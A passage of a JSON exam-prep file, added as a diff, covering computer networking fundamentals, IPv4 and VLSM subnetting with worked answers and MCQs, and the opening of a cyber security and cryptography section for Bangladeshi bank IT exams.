@@ -1,0 +1,701 @@
+{
+  "id": "it-networks-security",
+  "name": "Computer Networks & Cyber Security",
+  "group": "IT & CSE",
+  "textbookRef": "Computer Networking (Kurose & Ross) • Data Communications (Forouzan)",
+  "examWeight": "BB AP, Bank Officer IT, BTCL & BCC: 20–25% (CIDR Subnetting + Crypto!)",
+  "topics": [
+    {
+      "id": "networks-subnetting-security",
+      "title": "2. Computer Networks — OSI & TCP/IP Model, Routing, Switching & IPv4/IPv6 CIDR Subnetting",
+      "textbook": "Kurose & Ross Ch. 1–5 • Behrouz Forouzan",
+      "basicsBn": "নেটওয়ার্কিংয়ে OSI মডেলের ৭টি স্তর (Physical → Data Link → Network → Transport → Session → Presentation → Application), প্রতিটি স্তরের ডেটা ইউনিট (PDU: Bits → Frames → Packets → Segments → Data), ডিভাইস (Hub, Switch, Router) এবং প্রটোকল মুখস্থ রাখা বাধ্যতামূলক। Bank IT ও BUET CSE লিখিত পরীক্ষায় IPv4 CIDR Subnetting ও VLSM (Variable Length Subnet Mask) থেকে প্রায় প্রতিবার নিখুঁত অঙ্ক আসে। পাশাপাশি TCP বনাম UDP, 3-Way Handshake, Flow Control ও Congestion Control, এবং রাউটিং প্রটোকল (RIP, OSPF, BGP) ও DNS/DHCP প্রক্রিয়া জানা থাকলে নেটওয়ার্কিংয়ের যেকোনো কঠিন প্রশ্ন সহজেই সমাধান করা যায়।",
+      "sections": [
+        {
+          "heading": "OSI 7-Layer vs TCP/IP Model & Data Encapsulation",
+          "body": "নেটওয়ার্কে এক কম্পিউটার থেকে অন্য কম্পিউটারে ডেটা পাঠানোর পুরো প্রক্রিয়াকে মডুলার করার জন্য ISO-এর OSI ৭-স্তর মডেল এবং ইন্টারনেটের বাস্তব TCP/IP ৪-স্তর (বা ৫-স্তর) মডেল ব্যবহৃত হয়। প্রেরক প্রান্তে উপর থেকে নিচে প্রতিটি স্তর নিজের হেডার যোগ করে (Encapsulation) এবং প্রাপক প্রান্তে নিচ থেকে উপরে হেডার খুলে ফেলে (Decapsulation)।",
+          "bullets": [
+            "L1 Physical (Bits): কেবল, ফাইবার, রিপিটার ও Hub (Layer-1 ডিভাইস — সব পোর্টে সিগন্যাল ব্রডকাস্ট করে, ১টি মাত্র Collision Domain ও ১টি Broadcast Domain)।",
+            "L2 Data Link (Frames): ৪৮-বিট MAC অ্যাড্রেস, Error Detection (CRC), Ethernet CSMA/CD ও Wi-Fi CSMA/CA। Switch ও Bridge এখানে কাজ করে — Switch প্রতি পোর্টে আলাদা Collision Domain তৈরি করে, কিন্তু Broadcast Domain ভাগ করে না (VLAN ছাড়া)।",
+            "L3 Network (Packets): লজিক্যাল অ্যাড্রেসিং (IPv4 32-bit, IPv6 128-bit) ও রাউটিং (IP, ICMP, OSPF, BGP)। Router এখানে কাজ করে — এটি Broadcast Domain ভাগ করে!",
+            "L4 Transport (Segments/Datagrams): Process-to-Process যোগাযোগ (Port Number 0–65535), TCP ও UDP। L5 Session, L6 Presentation (Encryption/Compression/SSL-TLS), L7 Application (HTTP, DNS, SMTP, FTP, DHCP) — TCP/IP মডেলে L5–L7 একসাথে Application Layer হিসেবে থাকে।"
+          ]
+        },
+        {
+          "heading": "IPv4 Addressing, Classful vs CIDR & VLSM Subnetting Intuition",
+          "body": "IPv4 অ্যাড্রেস ৩২ বিটের (৪টি অক্টেট × ৮ বিট)। পুরনো Classful অ্যাড্রেসিংয়ে (Class A: `1–126`, Class B: `128–191`, Class C: `192–223`, Class D Multicast: `224–239`, Class E Reserved: `240–255`) প্রচুর IP অপচয় হতো বলে আধুনিক ইন্টারনেটে Classless Inter-Domain Routing (CIDR) এবং VLSM ব্যবহৃত হয়।",
+          "bullets": [
+            "Special Reserved IPv4 Addresses: `127.0.0.0/8` (Loopback — নিজের মেশিন টেস্ট, যেমন `127.0.0.1`), `169.254.0.0/16` (APIPA — DHCP ব্যর্থ হলে Windows স্বয়ংক্রিয়ভাবে দেয়), Private IPs (RFC 1918: `10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16` — ইন্টারনেটে রাউট হয় না, NAT লাগে)।",
+            "CIDR Subnetting Core Formula: প্রিফিক্স `/p` হলে হোস্ট বিট `h = 32 - p`। প্রতি সাবনেটে মোট IP = `2^h`, ব্যবহারযোগ্য হোস্ট = `2^h - 2` (১টি Network ID ও ১টি Broadcast ID বাদ যায়)।",
+            "VLSM (Variable Length Subnet Mask): বিভিন্ন ব্রাঞ্চের ভিন্ন হোস্ট চাহিদা অনুযায়ী সাবনেট করার নিয়ম হলো — **সবচেয়ে বড় হোস্ট চাহিদা থেকে শুরু করে ছোটর দিকে** সাবনেট বরাদ্দ করা!",
+            "IPv6 Essentials: ১২৮ বিট (৮ গ্রুপ × ৪ হেক্স ডিজিট, কোলন দিয়ে আলাদা), মোট `2^128` অ্যাড্রেস। IPv6-এ কোনো Broadcast নেই (Multicast/Anycast আছে), Loopback = `::1`, এবং NAT-এর প্রয়োজন পড়ে না।"
+          ]
+        },
+        {
+          "heading": "Transport Layer — TCP Handshake, Flow vs Congestion Control & UDP",
+          "body": "Transport Layer নেটওয়ার্কের হোস্ট-টু-হোস্ট ডেলিভারিকে নির্দিষ্ট অ্যাপ্লিকেশন প্রসেস-টু-প্রসেস (Socket = IP + Port) ডেলিভারিতে রূপান্তর করে।",
+          "bullets": [
+            "TCP 3-Way Handshake (Connection Setup): Client → `SYN` → Server → `SYN-ACK` → Client → `ACK`। সংযোগ বিচ্ছিন্ন করতে ৪-ধাপ (`FIN → ACK → FIN → ACK`) ব্যবহৃত হয়।",
+            "Flow Control vs Congestion Control: Flow Control প্রাপকের (Receiver) বাফার ওভারফ্লো ঠেকায় (`rwnd` — Sliding Window); আর Congestion Control নেটওয়ার্কের রাউটার জ্যাম ঠেকায় (`cwnd` — Slow Start, Congestion Avoidance AIMD, Fast Retransmit)।",
+            "UDP (User Datagram Protocol): Connectionless, মাত্র ৮-বাইট হেডার (TCP-র সর্বনিম্ন ২০ বাইট), কোনো রিট্রান্সমিশন বা অর্ডারিং গ্যারান্টি নেই — তাই DNS, DHCP, VoIP, লাইভ ভিডিও ও অনলাইন গেমিংয়ে ব্যবহৃত হয়।"
+          ]
+        },
+        {
+          "heading": "Routing Algorithms & Core Application Protocols (DNS, DHCP, ARP, NAT)",
+          "body": "একটি প্যাকেট সোর্স থেকে গন্তব্যে পৌঁছাতে ARP, DHCP, DNS ও রাউটিং প্রটোকল একসাথে সমন্বয় করে।",
+          "bullets": [
+            "Routing Protocols: RIP হলো Distance Vector (Bellman-Ford, মেট্রিক Hop Count, সর্বোচ্চ ১৫ হপ); OSPF হলো Link-State (Dijkstra, মেট্রিক Bandwidth/Cost, দ্রুত কনভার্জ করে); BGP হলো ইন্টারনেটের Autonomous Systems-এর মধ্যে Path-Vector প্রটোকল।",
+            "ARP (Address Resolution Protocol): জানা IP অ্যাড্রেস থেকে স্থানীয় LAN-এর অজানা **MAC অ্যাড্রেস** বের করে (Broadcast Request, Unicast Reply)।",
+            "DHCP (Dynamic Host Configuration Protocol — UDP 67/68): স্বয়ংক্রিয়ভাবে IP, Subnet Mask, Gateway ও DNS দেয় **DORA** ৪ ধাপে: Discover → Offer → Request → Acknowledge।",
+            "DNS & NAT: DNS ডোমেইন নামকে IP-তে রূপান্তর করে (Port 53 — সাধারণত UDP, জোন ট্রান্সফারে TCP)। NAT/PAT প্রাইভেট LAN IP-গুলোকে পাবলিক IP-তে অনুবাদ করে IPv4 সংকট সামাল দেয়।"
+          ]
+        },
+        {
+          "heading": "Switching, Collision vs Broadcast Domains & VLANs",
+          "body": "নেটওয়ার্ক পারফরম্যান্স ও ডিজাইন সংক্রান্ত BUET/BB AP MCQ-তে Hub, Switch ও Router-এর ডোমেইন বিভাজন সবচেয়ে বেশি আসে।",
+          "bullets": [
+            "Hub (L1): সব পোর্ট ১টি Collision Domain এবং ১টি Broadcast Domain-এ থাকে (Half-Duplex)।",
+            "Switch (L2): প্রতিটি পোর্ট আলাদা Collision Domain (Full-Duplex), তবে সব পোর্ট একই Broadcast Domain-এ থাকে। ম্যাক টেবিল (CAM Table) শিখে ফ্রেম ফরওয়ার্ড করে।",
+            "Router (L3): প্রতিটি ইন্টারফেস আলাদা Collision Domain **এবং** আলাদা Broadcast Domain তৈরি করে!",
+            "VLAN (IEEE 802.1Q) ও STP (Spanning Tree Protocol): VLAN একটি ফিজিক্যাল সুইচকে লজিক্যালি একাধিক Broadcast Domain-এ ভাগ করে; আর STP সুইচড নেটওয়ার্কে Layer-2 লুপ (Broadcast Storm) ঠেকায়।"
+          ]
+        }
+      ],
+      "tables": [
+        {
+          "title": "OSI 7 Layers — Complete Protocol, Device & PDU Matrix",
+          "headers": [
+            "Layer",
+            "Name",
+            "PDU",
+            "Key Protocols",
+            "Devices",
+            "Core Responsibility"
+          ],
+          "rows": [
+            [
+              "L7",
+              "Application",
+              "Data",
+              "HTTP, HTTPS, DNS, SMTP, FTP, DHCP, SSH",
+              "Host / Proxy / L7 Firewall",
+              "End-user network services"
+            ],
+            [
+              "L6",
+              "Presentation",
+              "Data",
+              "TLS/SSL, JPEG, ASCII, UTF-8, MIME",
+              "Host / Gateway",
+              "Encryption, compression, encoding"
+            ],
+            [
+              "L5",
+              "Session",
+              "Data",
+              "NetBIOS, RPC, PPTP",
+              "Host / Gateway",
+              "Session setup, sync & teardown"
+            ],
+            [
+              "L4",
+              "Transport",
+              "Segment (TCP) / Datagram (UDP)",
+              "TCP, UDP",
+              "Firewall / Load Balancer",
+              "Port addressing, reliability, flow/congestion control"
+            ],
+            [
+              "L3",
+              "Network",
+              "Packet",
+              "IPv4, IPv6, ICMP, OSPF, RIP, BGP, IPsec",
+              "Router, L3 Switch",
+              "Logical IP addressing & routing"
+            ],
+            [
+              "L2",
+              "Data Link",
+              "Frame",
+              "Ethernet (802.3), Wi-Fi (802.11), ARP, PPP, VLAN",
+              "Switch, Bridge, NIC",
+              "MAC addressing, framing, CRC error check"
+            ],
+            [
+              "L1",
+              "Physical",
+              "Bits",
+              "Cat6, Fiber Optics, RJ45, Wi-Fi Radio",
+              "Hub, Repeater, Modem",
+              "Raw bit transmission over medium"
+            ]
+          ]
+        },
+        {
+          "title": "TCP vs UDP & High-Yield Port Numbers",
+          "headers": [
+            "Feature",
+            "TCP (Transmission Control Protocol)",
+            "UDP (User Datagram Protocol)"
+          ],
+          "rows": [
+            [
+              "Connection",
+              "Connection-oriented (3-Way Handshake)",
+              "Connectionless (No handshake)"
+            ],
+            [
+              "Reliability & Order",
+              "Reliable (ACK, Retransmission, Sequence No.)",
+              "Unreliable / Best-effort (No ACK, no ordering)"
+            ],
+            [
+              "Header Size",
+              "20–60 bytes (Higher overhead)",
+              "Fixed 8 bytes (Very low overhead)"
+            ],
+            [
+              "Flow & Congestion Control",
+              "Yes (Sliding Window + AIMD/Slow Start)",
+              "No"
+            ],
+            [
+              "Common Protocols & Ports",
+              "FTP(20/21), SSH(22), Telnet(23), SMTP(25), HTTP(80), POP3(110), IMAP(143), HTTPS(443), RDP(3389)",
+              "DNS(53), DHCP(67/68), TFTP(69), SNMP(161), NTP(123), VoIP/Streaming"
+            ]
+          ]
+        }
+      ],
+      "formulas": [
+        {
+          "name": "IPv4 CIDR Subnetting Formulas",
+          "eq": "Host Bits h = 32 - Prefix\nTotal IPs per Subnet = 2^h\nUsable Hosts per Subnet = 2^h - 2\nBlock Size (Jump) = 256 - Last Non-Zero Mask Octet"
+        },
+        {
+          "name": "Quick CIDR Mask Cheat Sheet (/24 to /30)",
+          "eq": "/24 = .0 (254)  | /25 = .128 (126) | /26 = .192 (62)\n/27 = .224 (30) | /28 = .240 (14)  | /29 = .248 (6) | /30 = .252 (2)"
+        },
+        {
+          "name": "Private IPv4 Ranges (RFC 1918)",
+          "eq": "Class A: 10.0.0.0 – 10.255.255.255 (/8)\nClass B: 172.16.0.0 – 172.31.255.255 (/12)\nClass C: 192.168.0.0 – 192.168.255.255 (/16)"
+        },
+        {
+          "name": "Well-Known Ports",
+          "eq": "FTP: 20/21 | SSH: 22 | Telnet: 23 | SMTP: 25 | DNS: 53\nDHCP: 67/68 | HTTP: 80 | POP3: 110 | IMAP: 143 | HTTPS: 443"
+        },
+        {
+          "name": "TCP Handshake & DHCP DORA",
+          "eq": "TCP Setup: SYN → SYN-ACK → ACK\nDHCP 4-Step: Discover → Offer → Request → Acknowledge (DORA)"
+        },
+        {
+          "name": "Domain Isolation Rule",
+          "eq": "Hub: 1 Collision, 1 Broadcast\nSwitch (N ports): N Collision, 1 Broadcast\nRouter (N ports): N Collision, N Broadcast"
+        },
+        {
+          "name": "Transmission vs Propagation Delay",
+          "eq": "d_trans = Packet Size (L bits) / Bandwidth (R bps)\nd_prop  = Distance (d meters) / Signal Speed (s m/s)"
+        }
+      ],
+      "workedExamples": [
+        {
+          "title": "IPv4 CIDR Subnetting — Both `/26` and `/28` Step-by-Step",
+          "problem": "Find the Subnet Mask, Network Address, Broadcast Address, and Usable Host Range for:\n(a) `172.16.45.200/26`\n(b) `192.168.5.37/28`",
+          "steps": "(a) IP = 172.16.45.200/26:\n  1. Host bits h = 32 - 26 = 6.\n  2. Subnet Mask: 24 + 2 bits in 4th octet = 11000000₂ = 128 + 64 = 192 → 255.255.255.192.\n  3. Block Size = 2⁶ = 64 (or 256 - 192 = 64).\n  4. Subnet blocks in 4th octet: 0–63, 64–127, 128–191, 192–255.\n  5. 200 falls in block 192–255:\n     - Network Address   = 172.16.45.192\n     - Broadcast Address = 172.16.45.255\n     - Usable Range      = 172.16.45.193 to 172.16.45.254 (2⁶ - 2 = 62 hosts)\n\n(b) IP = 192.168.5.37/28:\n  1. Host bits h = 32 - 28 = 4.\n  2. Subnet Mask: 4 bits in 4th octet = 11110000₂ = 240 → 255.255.255.240.\n  3. Block Size = 2⁴ = 16 (256 - 240 = 16).\n  4. Subnet blocks: 0–15, 16–31, 32–47, 48–63, ...\n  5. 37 falls in block 32–47:\n     - Network Address   = 192.168.5.32\n     - Broadcast Address = 192.168.5.47\n     - Usable Range      = 192.168.5.33 to 192.168.5.46 (2⁴ - 2 = 14 hosts)"
+        },
+        {
+          "title": "VLSM Subnetting Design for 3 Bank Branches (BB AP Pattern)",
+          "problem": "Given the network block `192.168.50.0/24`, design a Variable Length Subnet Mask (VLSM) scheme for:\n  - Branch A: 100 hosts\n  - Branch B: 50 hosts\n  - Branch C: 25 hosts",
+          "steps": "Rule: Always allocate from LARGEST host requirement to SMALLEST!\n\n1. Branch A (Needs 100 hosts):\n   - Find smallest h where 2^h - 2 ≥ 100 → h = 7 (2⁷ - 2 = 126 hosts).\n   - Prefix = 32 - 7 = /25 | Mask = 255.255.255.128 | Block Size = 128.\n   - Subnet:    192.168.50.0/25\n   - Usable:    192.168.50.1 – 192.168.50.126\n   - Broadcast: 192.168.50.127\n\n2. Branch B (Needs 50 hosts) — starts immediately at .128:\n   - Find smallest h where 2^h - 2 ≥ 50 → h = 6 (2⁶ - 2 = 62 hosts).\n   - Prefix = 32 - 6 = /26 | Mask = 255.255.255.192 | Block Size = 64.\n   - Subnet:    192.168.50.128/26\n   - Usable:    192.168.50.129 – 192.168.50.190\n   - Broadcast: 192.168.50.191\n\n3. Branch C (Needs 25 hosts) — starts immediately at .192:\n   - Find smallest h where 2^h - 2 ≥ 25 → h = 5 (2⁵ - 2 = 30 hosts).\n   - Prefix = 32 - 5 = /27 | Mask = 255.255.255.224 | Block Size = 32.\n   - Subnet:    192.168.50.192/27\n   - Usable:    192.168.50.193 – 192.168.50.222\n   - Broadcast: 192.168.50.223\n\nRemaining Unallocated Space: 192.168.50.224/27 (.224 to .255) saved for future growth!"
+        }
+      ],
+      "setterTraps": [
+        "BUET Trap #1 (Switch vs Router): Layer-2 Switch MAC অ্যাড্রেস দেখে ফ্রেম ফরওয়ার্ড করে (Collision Domain ভাগ করে, কিন্তু Broadcast Domain ভাগ করে না); Router IP দেখে প্যাকেট রাউট করে এবং Broadcast Domain ভাগ করে!",
+        "Bank IT Trap #2 (TCP vs UDP): TCP = Connection-oriented, Reliable (3-way handshake: SYN → SYN-ACK → ACK); UDP = Connectionless, Fast (DNS, DHCP, VoIP, Video Streaming)।",
+        "Subnetting Trap #3 (Usable vs Total IPs): `/28`-এ মোট IP `2⁴ = 16`টি, কিন্তু ব্যবহারযোগ্য হোস্ট `16 - 2 = 14`টি! প্রশ্ন 'Total IPs' না 'Usable Hosts' চেয়েছে ভালো করে পড়ুন।",
+        "Networking Trap #4 (Class A Loopback): `127.0.0.1` হলো Loopback Address — তাই Class A পাবলিক রেঞ্জ `1–126` (১২৭ নয়!)। আর `169.254.x.x` হলো APIPA (DHCP না পেলে)।",
+        "Routing Trap #5 (RIP vs OSPF): RIP Bellman-Ford (Distance Vector, max 15 hops) ব্যবহার করে; OSPF Dijkstra (Link State) ব্যবহার করে — ভুল করবেন না!"
+      ],
+      "uncommonFramework": "যেকোনো IPv4 Subnetting বা VLSM অঙ্ক ৪ লাইনে শেষ করুন:\n১) হোস্ট বিট `h = 32 - CIDR` বের করুন (অথবা চাহিদা অনুযায়ী `2^h - 2 ≥ Hosts` থেকে `h` নিন)।\n২) Block Size = `2^h` (অথবা `256 - subnet_octet`)।\n৩) Network ID = Block Size-এর সেই গুণিতক যা প্রদত্ত IP-এর ঠিক নিচে বা সমান।\n৪) Broadcast ID = `Next Network ID - 1`; Usable Range = `(Net + 1)` থেকে `(Broadcast - 1)`!",
+      "mcqs": [
+        {
+          "q": "What is the subnet mask and number of usable host IP addresses for a `/27` IPv4 network?",
+          "options": [
+            "255.255.255.192 and 62 hosts",
+            "255.255.255.224 and 30 hosts",
+            "255.255.255.240 and 14 hosts",
+            "255.255.255.128 and 126 hosts"
+          ],
+          "ans": 1,
+          "examTag": "BB AP / BUET CSE",
+          "exp": "Step 1: /27 = 24 + 3 bits in 4th octet = 128 + 64 + 32 = 224 → Mask = 255.255.255.224.\nStep 2: Host bits h = 32 - 27 = 5.\nStep 3: Usable hosts = 2⁵ - 2 = 32 - 2 = 30."
+        },
+        {
+          "q": "Which standard TCP port numbers are used by SSH, HTTP, and HTTPS respectively?",
+          "options": [
+            "21, 80, 443",
+            "22, 80, 443",
+            "23, 8080, 443",
+            "25, 53, 80"
+          ],
+          "ans": 1,
+          "examTag": "Bank IT / BCS ICT",
+          "exp": "SSH = 22 (secure shell), HTTP = 80, HTTPS = 443. (FTP = 21, Telnet = 23, SMTP = 25, DNS = 53)."
+        },
+        {
+          "q": "The TCP 3-way handshake sequence to establish a reliable connection is:",
+          "options": [
+            "ACK → SYN → FIN",
+            "SYN → SYN-ACK → ACK",
+            "SYN → ACK → FIN",
+            "REQ → RES → ACK"
+          ],
+          "ans": 1,
+          "examTag": "BUET / BTCL IT",
+          "exp": "Client sends SYN → Server replies SYN-ACK → Client confirms with ACK."
+        },
+        {
+          "q": "What is the network address of the host IP `192.168.10.75/26`?",
+          "options": [
+            "192.168.10.0",
+            "192.168.10.64",
+            "192.168.10.128",
+            "192.168.10.32"
+          ],
+          "ans": 1,
+          "examTag": "BUET CSE / BB AP",
+          "exp": "Step 1: /26 → h = 32 - 26 = 6 → Block size = 2⁶ = 64.\nStep 2: Subnets are .0, .64, .128, .192.\nStep 3: 75 falls between 64 and 127.\nAnswer: Network Address = 192.168.10.64."
+        },
+        {
+          "q": "Which protocol maps a known IPv4 address to its corresponding 48-bit MAC address within a LAN?",
+          "options": [
+            "DNS",
+            "DHCP",
+            "ARP",
+            "ICMP"
+          ],
+          "ans": 2,
+          "examTag": "Combined Bank IT / BUET",
+          "exp": "ARP (Address Resolution Protocol) broadcasts an ARP Request asking 'Who has IP X?' and receives the target's MAC address."
+        },
+        {
+          "q": "A 24-port Layer-2 Ethernet Switch (without VLANs) creates how many Collision Domains and Broadcast Domains?",
+          "options": [
+            "1 Collision, 24 Broadcast",
+            "24 Collision, 1 Broadcast",
+            "24 Collision, 24 Broadcast",
+            "1 Collision, 1 Broadcast"
+          ],
+          "ans": 1,
+          "examTag": "BUET CSE / PGCB IT",
+          "exp": "Each switch port is its own Collision Domain (24), while all ports belong to a single Broadcast Domain (1) unless divided by VLANs or a Router."
+        },
+        {
+          "q": "The 4-step DHCP IP assignment process (DORA) stands for:",
+          "options": [
+            "Detect, Open, Route, Assign",
+            "Discover, Offer, Request, Acknowledge",
+            "Deliver, Obtain, Reply, Accept",
+            "Dial, Organize, Register, Authenticate"
+          ],
+          "ans": 1,
+          "examTag": "Bank Officer IT / BTCL",
+          "exp": "DHCP DORA: Client broadcasts Discover → Server sends Offer → Client sends Request → Server confirms with Acknowledge."
+        },
+        {
+          "q": "OSPF (Open Shortest Path First) is a Link-State routing protocol that computes shortest paths using:",
+          "options": [
+            "Bellman-Ford Algorithm",
+            "Dijkstra's Algorithm",
+            "Kruskal's Algorithm",
+            "Prim's Algorithm"
+          ],
+          "ans": 1,
+          "examTag": "BB AP / BUET CSE",
+          "exp": "OSPF uses Dijkstra's Shortest Path First (SPF) algorithm on its Link-State Database; RIP uses Bellman-Ford (Distance Vector)."
+        },
+        {
+          "q": "How many bits long is an IPv6 address, and what is the IPv6 loopback address?",
+          "options": [
+            "64 bits and 127.0.0.1",
+            "128 bits and ::1",
+            "128 bits and ::0",
+            "256 bits and FF02::1"
+          ],
+          "ans": 1,
+          "examTag": "BCS ICT / Bank IT",
+          "exp": "IPv6 uses 128-bit hexadecimal addresses (2^128 addresses). Its loopback address is `0:0:0:0:0:0:0:1`, compressed as `::1`."
+        },
+        {
+          "q": "Which IPv4 prefix is most efficient (zero wasted host IPs) for a point-to-point Router-to-Router WAN link needing exactly 2 usable host IPs?",
+          "options": [
+            "/28",
+            "/29",
+            "/30",
+            "/27"
+          ],
+          "ans": 2,
+          "examTag": "BUET / BB AP",
+          "exp": "For /30, host bits h = 32 - 30 = 2 → Usable hosts = 2² - 2 = 2 (Mask 255.255.255.252). Ideal for point-to-point links!"
+        },
+        {
+          "q": "Which of the following IPv4 addresses belongs to the RFC 1918 Private IP range?",
+          "options": [
+            "172.32.10.5",
+            "172.20.14.8",
+            "192.169.1.1",
+            "11.0.0.1"
+          ],
+          "ans": 1,
+          "examTag": "Bank Officer IT / BCC",
+          "exp": "RFC 1918 Private ranges: `10.0.0.0/8`, `172.16.0.0 – 172.31.255.255`, and `192.168.0.0/16`. Only `172.20.14.8` is inside 172.16–172.31."
+        },
+        {
+          "q": "Which protocol is used by the `ping` and `traceroute` utilities to send diagnostic echo requests and error messages?",
+          "options": [
+            "ARP",
+            "ICMP",
+            "SMTP",
+            "SNMP"
+          ],
+          "ans": 1,
+          "examTag": "Govt IT / BCS ICT",
+          "exp": "ICMP (Internet Control Message Protocol, Layer 3) handles Echo Request/Reply (`ping`) and Time Exceeded messages (`traceroute`)."
+        }
+      ],
+      "written": [
+        {
+          "title": "BUET / BB AP Guaranteed Written — Complete IPv4 Subnetting Breakdown",
+          "question": "Given the IP address `192.168.1.100/27`, find:\n(a) Subnet Mask\n(b) Network Address\n(c) Broadcast Address\n(d) First & Last Usable Host IP\n(e) Total Usable Hosts",
+          "solution": "Given IP: 192.168.1.100/27\n\nStep 1 (Subnet Mask):\n  /27 = 24 + 3 bits in the 4th octet.\n  4th octet = 11100000₂ = 128 + 64 + 32 = 224.\n  Subnet Mask = 255.255.255.224\n\nStep 2 (Block Size / Subnet Jump):\n  Host bits h = 32 - 27 = 5\n  Block Size = 2⁵ = 32  (or 256 - 224 = 32)\n  Subnet ranges: 0–31, 32–63, 64–95, 96–127, ...\n\nStep 3 (Locate 100):\n  100 lies in the block 96 to 127.\n\nStep 4 (Final Values):\n  (a) Subnet Mask       = 255.255.255.224\n  (b) Network Address   = 192.168.1.96\n  (c) Broadcast Address = 192.168.1.127\n  (d) Usable Host Range = 192.168.1.97 to 192.168.1.126\n  (e) Usable Hosts      = 2⁵ - 2 = 30 hosts"
+        },
+        {
+          "title": "BUET CSE / BB AP Written — Full VLSM Subnetting for 4 Subnets",
+          "question": "Using `192.168.10.0/24`, allocate VLSM subnets for:\n  - Dept 1: 60 hosts\n  - Dept 2: 25 hosts\n  - Dept 3: 10 hosts\n  - Router WAN Link: 2 hosts\nShow Network ID, Mask, Usable Range, and Broadcast ID for each.",
+          "solution": "Sort largest to smallest: 60 → 25 → 10 → 2.\n\n1. Dept 1 (60 hosts): h = 6 (2⁶ - 2 = 62) → /26, Mask 255.255.255.192, Block = 64\n   - Network:   192.168.10.0/26\n   - Usable:    192.168.10.1 – 192.168.10.62\n   - Broadcast: 192.168.10.63\n\n2. Dept 2 (25 hosts): h = 5 (2⁵ - 2 = 30) → /27, Mask 255.255.255.224, Block = 32\n   - Network:   192.168.10.64/27\n   - Usable:    192.168.10.65 – 192.168.10.94\n   - Broadcast: 192.168.10.95\n\n3. Dept 3 (10 hosts): h = 4 (2⁴ - 2 = 14) → /28, Mask 255.255.255.240, Block = 16\n   - Network:   192.168.10.96/28\n   - Usable:    192.168.10.97 – 192.168.10.110\n   - Broadcast: 192.168.10.111\n\n4. Router WAN Link (2 hosts): h = 2 (2² - 2 = 2) → /30, Mask 255.255.255.252, Block = 4\n   - Network:   192.168.10.112/30\n   - Usable:    192.168.10.113 – 192.168.10.114\n   - Broadcast: 192.168.10.115\n\nAll subnets are aligned on exact power-of-2 boundaries with ZERO overlap!"
+        },
+        {
+          "title": "Bank IT / BTCL Written — TCP Flow Control vs Congestion Control & DNS Lookup",
+          "question": "(a) Distinguish between TCP Flow Control and TCP Congestion Control.\n(b) Briefly explain how a browser resolves `www.bb.org.bd` using DNS.",
+          "solution": "(a) Flow Control vs Congestion Control:\n  1. Flow Control (End-to-End):\n     - Purpose: Prevents a fast sender from overflowing a slow receiver's buffer.\n     - Mechanism: Receiver advertises its free buffer space (`rwnd` / Receive Window) in TCP header.\n  2. Congestion Control (Network-Wide):\n     - Purpose: Prevents overwhelming intermediate network routers/links.\n     - Mechanism: Sender maintains a Congestion Window (`cwnd`) using Slow Start (exponential growth), Congestion Avoidance (AIMD — linear growth, multiplicative decrease on packet loss), and Fast Retransmit.\n  - Effective Send Window = min(cwnd, rwnd).\n\n(b) DNS Resolution Flow for `www.bb.org.bd`:\n  1. Browser checks local OS/Browser DNS cache.\n  2. Queries Local Recursive DNS Resolver (ISP / 8.8.8.8).\n  3. Resolver queries Root Server (`.`) → gets TLD Server for `.bd`.\n  4. Resolver queries `.bd` TLD Server → gets Authoritative Name Server for `bb.org.bd`.\n  5. Authoritative Server returns the A Record (IPv4 address); Resolver caches it (for TTL seconds) and returns it to the browser."
+        }
+      ]
+    },
+    {
+      "id": "cyber-security-cryptography",
+      "title": "3. Cyber Security, Cryptography (AES/RSA/Hashing), OWASP Web Attacks & Network Defense",
+      "textbook": "Cryptography and Network Security (William Stallings) • Kurose & Ross Ch. 8",
+      "basicsBn": "বাংলাদেশ ব্যাংক রিজার্ভ হ্যাকের পর থেকে BB AP, Combined Bank Officer (IT) ও সরকারি আইটি পরীক্ষায় Cyber Security ও Cryptography-র গুরুত্ব বহুগুণ বেড়ে গেছে। নিরাপত্তার মূল ভিত্তি হলো CIA Triad — Confidentiality (গোপনীয়তা), Integrity (অখণ্ডতা) এবং Availability (প্রাপ্যতা)। ক্রিপ্টোগ্রাফিতে Symmetric Encryption (AES/DES — একই কী, খুব দ্রুত), Asymmetric Encryption (RSA/ECC — পাবলিক ও প্রাইভেট কী, কী-বিনিময় ও ডিজিটাল সিগনেচার), এবং One-Way Hashing (SHA-256, bcrypt — পাসওয়ার্ড স্টোরেজ ও ইন্টেগ্রিটি) জানা অপরিহার্য। ওয়েব ও নেটওয়ার্ক নিরাপত্তায় SQL Injection, XSS, CSRF, DDoS, Firewall, IDS/IPS এবং HTTPS (TLS) থেকে নিয়মিত MCQ ও লিখিত প্রশ্ন আসে।",
+      "sections": [
+        {
+          "heading": "CIA Triad, AAA Framework & Malware Taxonomy",
+          "body": "যেকোনো ব্যাংকিং বা সরকারি তথ্য ব্যবস্থার নিরাপত্তা নীতিমালা তৈরি হয় CIA Triad এবং AAA (Authentication, Authorization, Accounting) কাঠামোর ওপর ভিত্তি করে।",
+          "bullets": [
+            "CIA Triad: Confidentiality (অননুমোদিত ব্যক্তি ডেটা পড়তে পারবে না — Encryption দিয়ে নিশ্চিত), Integrity (ডেটা পরিবর্তিত হয়নি — Hashing/HMAC/Digital Signature দিয়ে নিশ্চিত), Availability (বৈধ ব্যবহারকারী সর্বদা সেবা পাবে — Redundancy ও DDoS Protection দিয়ে নিশ্চিত)।",
+            "AAA Framework: Authentication (আপনি কে? — Password/OTP/Biometrics), Authorization (আপনার কী করার অনুমতি আছে? — RBAC), Accounting/Auditing (আপনি কী করলেন তার লগ রাখা)।",
+            "Non-Repudiation (অস্বীকার প্রতিরোধ): প্রেরক পরে বলতে পারবে না 'আমি এই ট্রানজ্যাকশন করিনি' — এটি **Digital Signature** দিয়ে নিশ্চিত করা হয়।",
+            "Malware Types: Virus (হোস্ট ফাইলের সাথে যুক্ত হয়ে ছড়ায়), Worm (কোনো হোস্ট ফাইল ছাড়াই নেটওয়ার্কে স্বয়ংক্রিয়ভাবে ছড়ায়!), Trojan Horse (ভালো সফটওয়্যারের ছদ্মবেশে ক্ষতি করে), Ransomware (ফাইল এনক্রিপ্ট করে মুক্তিপণ দাবি করে), Rootkit (সিস্টেমের গভীরে লুকিয়ে অ্যাডমিন অ্যাক্সেস ধরে রাখে)।"
+          ]
+        },
+        {
+          "heading": "Cryptography — Symmetric, Asymmetric (RSA), Hashing & Digital Signatures",
+          "body": "ক্রিপ্টোগ্রাফি মূলত তিন ভাগে বিভক্ত — প্রতিটি আলাদা নিরাপত্তা লক্ষ্য পূরণ করে।",
+          "bullets": [
